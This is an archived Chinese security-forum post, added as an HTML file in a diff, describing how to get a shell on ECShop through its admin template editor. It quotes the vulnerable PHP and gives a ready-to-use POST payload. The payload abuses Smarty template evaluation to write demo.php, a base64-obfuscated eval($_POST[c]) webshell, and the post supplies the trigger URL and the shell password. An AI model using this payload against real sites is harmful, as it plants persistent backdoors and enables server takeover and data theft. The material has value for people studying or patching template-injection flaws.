@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Ecshop 后台getshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Ecshop 后台getshell</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2013-01-07 18:22:48
+
+<br>
+
+浏览：9226
+
+&nbsp;&nbsp;
+
+评论：56
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Ecshop 后台getshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-01-07 18:22:48</span>
+<span class="meta_comments"><a href="articles-21595.html#comments">56</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">9226</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">朋友说拿不到shell，就看了下，<img src="images/smilies/default/bq65.gif" smilieid="436" border="0" alt=""> <br>
+<font color="Sienna"><strong>禁止转载</strong></font><br>
+首先 ecshop用的是smarty 这样就可以通过它的fetch函数来执行模板<br>
+而模板里面可以执行他定义的php代码，这样只要可以写出模板 然后找到调用就可以拿到shell了<br>
+但是ecshop似乎不支持{php}{/php}这个标签来执行php代码<br>
+admin/template.php<div id="code0"><pre><code class="php">if ($_REQUEST['act'] == 'update_library')<br>
+{<br>
+&nbsp; &nbsp; check_authz_json('library_manage');<br>
+<br>
+&nbsp; &nbsp; $html = stripslashes(json_str_iconv($_POST['html']));<br>
+&nbsp; &nbsp; $lib_file = '../themes/' . $_CFG['template'] . '/library/' . $_POST['lib'] . '.lbi'; //模板文件<br>
+&nbsp; &nbsp; $lib_file = str_replace("0xa", '', $lib_file); // 过滤 0xa 非法字符<br>
+<br>
+&nbsp; &nbsp; $org_html = str_replace("\xEF\xBB\xBF", '', file_get_contents($lib_file));<br>
+<br>
+&nbsp; &nbsp; if (@file_exists($lib_file) === true &amp;&amp; @file_put_contents($lib_file, $html))//写出<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;@file_put_contents('../temp/backup/library/' . $_CFG['template'] . '-' . $_POST['lib'] . '.lbi', $org_html);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;make_json_result('', $_LANG['update_lib_success']);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; else<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;make_json_error(sprintf($_LANG['update_lib_failed'], 'themes/' . $_CFG['template'] . '/library'));<br>
+&nbsp; &nbsp; }<br>
+}</code></pre></div>那么找个比较方便调用了模板的文件<br>
+index.php<div id="code1"><pre><code class="php">if ($act == 'cat_rec')<br>
+{<br>
+&nbsp; &nbsp; $rec_array = array(1 =&gt; 'best', 2 =&gt; 'new', 3 =&gt; 'hot');<br>
+&nbsp; &nbsp; $rec_type = !empty($_REQUEST['rec_type']) ? intval($_REQUEST['rec_type']) : '1';<br>
+&nbsp; &nbsp; $cat_id = !empty($_REQUEST['cid']) ? intval($_REQUEST['cid']) : '0';<br>
+&nbsp; &nbsp; include_once('includes/cls_json.php');<br>
+&nbsp; &nbsp; $json = new JSON;<br>
+&nbsp; &nbsp; $result&nbsp; &nbsp;= array('error' =&gt; 0, 'content' =&gt; '', 'type' =&gt; $rec_type, 'cat_id' =&gt; $cat_id);<br>
+<br>
+&nbsp; &nbsp; $children = get_children($cat_id);<br>
+&nbsp; &nbsp; $smarty-&gt;assign($rec_array[$rec_type] . '_goods',&nbsp; &nbsp;&nbsp; &nbsp;get_category_recommend_goods($rec_array[$rec_type], $children));&nbsp; &nbsp; // 推荐商品<br>
+&nbsp; &nbsp; $smarty-&gt;assign('cat_rec_sign', 1);<br>
+&nbsp; &nbsp; $result['content'] = $smarty-&gt;fetch('library/recommend_' . $rec_array[$rec_type] . '.lbi');//使用了模板文件 该模板文件为recommend_best<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo 'library/recommend_' . $rec_array[$rec_type] . '.lbi';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo $rec_array[$rec_type];<br>
+&nbsp; &nbsp; die($json-&gt;encode($result));<br>
+}</code></pre></div>那么就有利用方法了<br>
+post包到http://localhost/ec/admin/template.php?act=update_library<br>
+Post内容：<div id="code2"><pre><code class="php">lib=recommend_best&amp;html={if fputs(fopen(base64_decode(ZGVtby5waHA),w),base64_decode(PD9waHAgQGV2YWwoJF9QT1NUW2NdKTsgPz5vaw))}11111{/if}</code></pre></div>然后访问http://localhost/ec/index.php?act=cat_rec<br>
+<br>
+shel地址：http://localhost/ec/demo.php<br>
+密码c</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
